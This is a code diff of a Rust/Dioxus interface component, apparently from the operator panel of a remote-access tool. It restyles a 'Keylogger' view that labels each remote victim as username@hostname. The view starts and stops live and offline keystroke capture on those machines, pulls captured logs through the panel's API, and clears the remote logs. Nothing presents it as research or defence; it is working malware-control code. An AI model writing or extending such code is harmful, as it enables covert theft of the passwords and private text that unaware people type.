@@ -1,9 +1,10 @@
 use crate::auth_state::AuthState;
-use crate::views::{CONTROLS_CSS, MAIN_CSS};
+use crate::tab_state::TabState;
 use dioxus::prelude::*;
 use futures_util::StreamExt;
 use shared::models::keylogger::KeyloggerAction;
 use std::time::Duration;
+use lucide_dioxus::{Keyboard, Trash2, Download, Play, Square};
 
 #[derive(serde::Deserialize)]
 struct ResultItem {
@@ -19,6 +20,17 @@ struct ResultsResponse {
 #[component]
 pub fn Keylogger(hwid: String) -> Element {
     let auth = use_context::<AuthState>();
+    let tab_state = use_context::<TabState>();
+    let display_name = tab_state.tabs.read()
+        .iter()
+        .find(|t| t.client_hwid.as_deref() == Some(hwid.as_str()))
+        .map(|t| {
+            let user = t.client_username.as_deref().unwrap_or("Unknown");
+            let host = t.client_hostname.as_deref().unwrap_or("Unknown");
+            format!("{}@{}", user, host)
+        })
+        .unwrap_or_else(|| hwid.chars().take(8).collect::<String>());
+
     let mut is_live_streaming = use_signal(|| false);
     let mut is_offline_recording = use_signal(|| false);
     let mut keystrokes_stream = use_signal(|| String::new());
@@ -160,7 +172,6 @@ pub fn Keylogger(hwid: String) -> Element {
         spawn(async move {
             let mut found = false;
             if let Some(client) = auth.api_client() {
-                // Poll for the result
                 for _ in 0..10 {
                     tokio::time::sleep(Duration::from_secs(2)).await;
                     if let Ok(resp) = client.get(format!("{}/api/clients/{}/results?plugin_id=8", api_url, hwid_clone)).send().await {
@@ -191,115 +202,153 @@ pub fn Keylogger(hwid: String) -> Element {
 
 
     rsx! {
-        document::Link { rel: "stylesheet", href: MAIN_CSS }
-        document::Link { rel: "stylesheet", href: CONTROLS_CSS }
-        div { class: "app-container",
-            div { class: "panel", style: "height: 100vh; display: flex; flex-direction: column; padding: 20px;",
-                // Header
-                div { class: "header-container", style: "margin-bottom: 20px;",
-                    div {
-                        h2 { class: "panel-title", "Live Keylogger" }
-                        p { class: "panel-subtitle", "Stream keystrokes in real-time or manage the offline logger." }
+        div {
+            class: "h-full flex flex-col font-['Inter'] text-[var(--text-primary)] bg-transparent",
+            
+            // Toolbar
+            div {
+                class: "flex items-center justify-between px-3 py-2 bg-[var(--surface-glass)] border-b border-[var(--border-subtle)]",
+                
+                // Left Side (Icon + Name)
+                div {
+                    class: "flex items-center gap-2",
+                    Keyboard { size: 13, style: "color: var(--accent);" }
+                    span {
+                        class: "text-xs font-medium text-[var(--text-primary)]",
+                        "{display_name}"
                     }
-                    div {
-                        span { class: if ws_connected() { "status-badge success" } else { "status-badge error" },
-                            { if ws_connected() { "WebSocket Connected" } else { "WebSocket Disconnected" } }
+                    
+                    div { class: "w-px h-4 bg-[var(--border-subtle)] mx-1" }
+                    
+                    span {
+                        class: "text-[10px] flex items-center gap-1.5",
+                        div {
+                            class: if ws_connected() {
+                                "w-1.5 h-1.5 rounded-full bg-[var(--severity-low)]"
+                            } else {
+                                "w-1.5 h-1.5 rounded-full bg-[var(--text-secondary)]"
+                            }
                         }
+                        if ws_connected() { "Live" } else { "Offline" }
+                    }
+                }
+                
+                // Right Side (Controls)
+                div {
+                    class: "flex items-center gap-2",
+                    
+                    // Live Stream Button
+                    button {
+                        class: "flex items-center gap-1.5 px-3 py-1 rounded text-[10px] font-medium transition-colors border-none outline-none cursor-pointer",
+                        style: if is_live_streaming() {
+                            "background: rgba(255, 51, 51, 0.15); color: var(--severity-high);"
+                        } else {
+                            "background: var(--accent-dim); color: var(--accent);"
+                        },
+                        onclick: move |_| {
+                            let new_state = !is_live_streaming();
+                            is_live_streaming.set(new_state);
+                            if new_state {
+                                action_sender.send(KeyloggerAction::Start);
+                            } else {
+                                action_sender.send(KeyloggerAction::Stop);
+                            }
+                        },
+                        if is_live_streaming() {
+                            Square { size: 12 }
+                            "Stop Live"
+                        } else {
+                            Play { size: 12 }
+                            "Start Live"
+                        }
+                    }
+
+                    div { class: "w-px h-4 bg-[var(--border-subtle)] mx-1" }
+                    
+                    // Offline Recording Toggle
+                    button {
+                        class: "flex items-center gap-1.5 px-3 py-1 rounded text-[10px] font-medium transition-colors border-none outline-none cursor-pointer",
+                        style: if is_offline_recording() {
+                            "background: rgba(255, 51, 51, 0.15); color: var(--severity-high);"
+                        } else {
+                            "background: var(--surface-hover); color: var(--text-primary);"
+                        },
+                        onclick: move |_| {
+                            let new_state = !is_offline_recording();
+                            is_offline_recording.set(new_state);
+                            if new_state {
+                                action_sender.send(KeyloggerAction::StartOffline);
+                            } else {
+                                action_sender.send(KeyloggerAction::StopOffline);
+                            }
+                        },
+                        if is_offline_recording() {
+                            Square { size: 12 }
+                            "Stop Offline Recording"
+                        } else {
+                            Play { size: 12 }
+                            "Start Offline Recording"
+                        }
+                    }
+
+                    // Fetch Offline Logs
+                    button {
+                        class: "flex items-center gap-1.5 px-3 py-1 rounded text-[10px] font-medium transition-colors border-none outline-none cursor-pointer bg-[var(--surface-hover)] text-[var(--text-primary)] hover:bg-[var(--surface-hover-subtle)]",
+                        disabled: is_fetching_logs(),
+                        onclick: fetch_logs,
+                        Download { size: 12 }
+                        if is_fetching_logs() { "Fetching..." } else { "Fetch Offline Logs" }
+                    }
+
+                    // Clear Actions
+                    button {
+                        class: "flex items-center justify-center w-6 h-6 rounded transition-colors bg-transparent border-none outline-none cursor-pointer text-[var(--text-secondary)] hover:bg-[rgba(239,68,68,0.1)] hover:text-[var(--severity-high)]",
+                        title: "Clear Live Viewer & Remote Logs",
+                        onclick: move |_| {
+                            keystrokes_stream.set(String::new());
+                            action_sender.send(KeyloggerAction::ClearOfflineLogs);
+                            fetched_offline_logs.set(String::new());
+                        },
+                        Trash2 { size: 12 }
+                    }
+                }
+            }
+
+            // Main Content Split
+            div {
+                class: "flex-1 flex gap-4 p-4 bg-[#0a0a0f] overflow-hidden",
+                
+                // Live Stream Area
+                div {
+                    class: "flex-1 flex flex-col",
+                    span { class: "text-xs font-medium text-[var(--text-secondary)] mb-2", "Live Stream" }
+                    textarea {
+                        id: "keylogger-live-textarea",
+                        class: "flex-1 resize-none bg-[#111118] text-[var(--text-primary)] font-mono text-sm p-4 rounded-xl border border-[var(--border-subtle)] outline-none focus:border-[var(--accent)] transition-colors",
+                        readonly: true,
+                        "data-autoscroll": "true",
+                        value: "{keystrokes_stream}",
+                        placeholder: "Waiting for keystrokes..."
                     }
                 }
 
-                // Controls Row
-                div { class: "controls-row", style: "margin-bottom: 20px; display: flex; gap: 10px; flex-wrap: wrap;",
-                    div { class: "control-group",
-                        h3 { "Online Stream" }
-                        div { class: "button-group",
+                // Offline Logs Area
+                if !fetched_offline_logs().is_empty() {
+                    div {
+                        class: "flex-1 flex flex-col",
+                        div {
+                            class: "flex justify-between items-center mb-2",
+                            span { class: "text-xs font-medium text-[var(--text-secondary)]", "Fetched Offline Logs" }
                             button {
-                                class: if is_live_streaming() { "btn danger" } else { "btn success" },
-                                onclick: move |_| {
-                                    let new_state = !is_live_streaming();
-                                    is_live_streaming.set(new_state);
-                                    if new_state {
-                                        action_sender.send(KeyloggerAction::Start);
-                                    } else {
-                                        action_sender.send(KeyloggerAction::Stop);
-                                    }
-                                },
-                                { if is_live_streaming() { "Stop Live Stream" } else { "Start Live Stream" } }
-                            }
-                            button {
-                                class: "btn outline",
-                                onclick: move |_| keystrokes_stream.set(String::new()),
-                                "Clear Viewer"
+                                class: "text-[10px] text-[var(--text-secondary)] hover:text-[var(--text-primary)] bg-transparent border-none cursor-pointer transition-colors",
+                                onclick: move |_| fetched_offline_logs.set(String::new()),
+                                "Close Viewer"
                             }
                         }
-                    }
-                    div { class: "control-group",
-                        h3 { "Offline Logger" }
-                        div { class: "button-group",
-                            button {
-                                class: if is_offline_recording() { "btn danger" } else { "btn primary" },
-                                onclick: move |_| {
-                                    let new_state = !is_offline_recording();
-                                    is_offline_recording.set(new_state);
-                                    if new_state {
-                                        action_sender.send(KeyloggerAction::StartOffline);
-                                    } else {
-                                        action_sender.send(KeyloggerAction::StopOffline);
-                                    }
-                                },
-                                { if is_offline_recording() { "Stop Offline Logger" } else { "Start Offline Logger" } }
-                            }
-                            button {
-                                class: "btn warning",
-                                disabled: is_fetching_logs(),
-                                onclick: fetch_logs,
-                                { if is_fetching_logs() { "Fetching..." } else { "Fetch Offline Logs" } }
-                            }
-                            button {
-                                class: "btn danger",
-                                onclick: move |_| {
-                                    action_sender.send(KeyloggerAction::ClearOfflineLogs);
-                                    fetched_offline_logs.set(String::new());
-                                },
-                                "Clear Remote Logs"
-                            }
-                        }
-                    }
-                }
-
-                // Main Content Split
-                div { style: "display: flex; gap: 20px; flex: 1; min-height: 0;",
-                    // Live Stream Area
-                    div { style: "flex: 1; display: flex; flex-direction: column;",
-                        h3 { style: "margin-bottom: 10px; font-size: 14px; color: var(--text-secondary);", "Live Stream" }
                         textarea {
-                            id: "keylogger-live-textarea",
-                            class: "terminal-textarea",
-                            style: "flex: 1; resize: none; background: #0f111a; color: #a6accd; font-family: 'JetBrains Mono', monospace; padding: 15px; border-radius: 8px; border: 1px solid var(--border-color);",
+                            class: "flex-1 resize-none bg-[#111118] text-[#fbbf24] font-mono text-sm p-4 rounded-xl border border-[var(--border-subtle)] outline-none",
                             readonly: true,
-                            "data-autoscroll": "true",
-                            value: "{keystrokes_stream}",
-                            placeholder: "Waiting for keystrokes..."
-                        }
-                    }
-
-                    // Offline Logs Area (Conditionally visible)
-                    if !fetched_offline_logs().is_empty() {
-                        div { style: "flex: 1; display: flex; flex-direction: column;",
-                            div { style: "display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px;",
-                                h3 { style: "font-size: 14px; color: var(--text-secondary);", "Fetched Offline Logs" }
-                                button {
-                                    class: "btn sm outline",
-                                    onclick: move |_| fetched_offline_logs.set(String::new()),
-                                    "Close Viewer"
-                                }
-                            }
-                            textarea {
-                                class: "terminal-textarea",
-                                style: "flex: 1; resize: none; background: #1a1525; color: #fbbf24; font-family: 'JetBrains Mono', monospace; padding: 15px; border-radius: 8px; border: 1px solid var(--border-color);",
-                                readonly: true,
-                                value: "{fetched_offline_logs}"
-                            }
+                            value: "{fetched_offline_logs}"
                         }
                     }
                 }
